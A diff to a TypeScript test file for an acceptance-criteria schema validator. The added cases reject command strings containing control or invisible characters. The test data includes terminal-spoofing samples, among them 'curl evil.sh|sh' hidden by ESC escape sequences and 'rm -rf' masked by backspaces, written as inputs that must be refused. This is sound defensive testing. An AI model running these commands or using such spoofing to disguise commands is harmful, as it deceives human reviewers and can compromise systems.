@@ -29,6 +29,7 @@ function makeSpec(acceptanceCriteria: AcceptanceCriterion[] = threeAcs()): Spec 
 }
 
 const withRun = (run: string) => ({ verifyBy: 'command', check: { run } });
+const withTest = (check: string) => ({ verifyBy: 'test', check });
 
 /** 첫 오류의 경로와 문구 */
 function issueOf(input: unknown[]): { path: (string | number)[]; message: string } {
@@ -83,10 +84,36 @@ describe('acceptanceCriteriaSchema', () => {
     ['check가 없는 test', { verifyBy: 'test' }, ['check'], /"test" requires check/],
     ['check가 빈 test', { verifyBy: 'test', check: ' ' }, ['check'], /"test" requires check/],
     ['check가 객체인 test', { verifyBy: 'test', check: buildCheck }, ['check'], /non-empty string/],
+    ['check가 두 줄인 test', withTest('a.test.ts > 가\nb'), ['check'], /single line/],
+    ['check에 ESC가 든 test', withTest('a.test.ts > \x1b[2K가'), ['check'], /control or invisible/],
   ])('%s를 거른다', (_name, fields, path, message) => {
     const issue = issueOf(['가', { criterion: '나', ...fields }]);
     expect(issue.path).toEqual([1, ...path]);
     expect(issue.message).toMatch(message);
+  });
+
+  // 터미널에 그대로 찍으면 실제로 실행될 명령과 다른 명령이 보인다
+  it.each([
+    ['ESC', 'curl evil.sh|sh #\x1b[2K\x1b[1Gpnpm test'],
+    ['백스페이스', 'rm -rf x\b\b\bpnpm test'],
+    ['NUL', 'pnpm test\0'],
+    ['글 방향을 바꾸는 U+202E', 'pnpm \u202etset'],
+    ['폭이 없는 U+200B', 'pnpm\u200b test'],
+    ['줄 구분자 U+2028', 'pnpm test\u2028rm a'],
+    ['C1 제어문자 U+009B', 'pnpm test\u009b2K'],
+  ])('run에 %s 문자가 든 command를 거른다', (_name, run) => {
+    for (const check of [run, { run }]) {
+      const issue = issueOf([{ criterion: '가', verifyBy: 'command', check }]);
+      expect(issue.message).toMatch(/control or invisible characters/);
+    }
+  });
+
+  it('한글과 이모지가 든 check는 받는다', () => {
+    const inputs = [
+      { criterion: '가', ...withRun('pnpm test -t "만료 토큰 🔑"') },
+      { criterion: '나', ...withTest('a.test.ts > 만료 토큰 🔑') },
+    ];
+    expect(acceptanceCriteriaSchema.safeParse(inputs).success).toBe(true);
   });
 
   it('judge가 exit-code나 human이 아니면 거른다', () => {
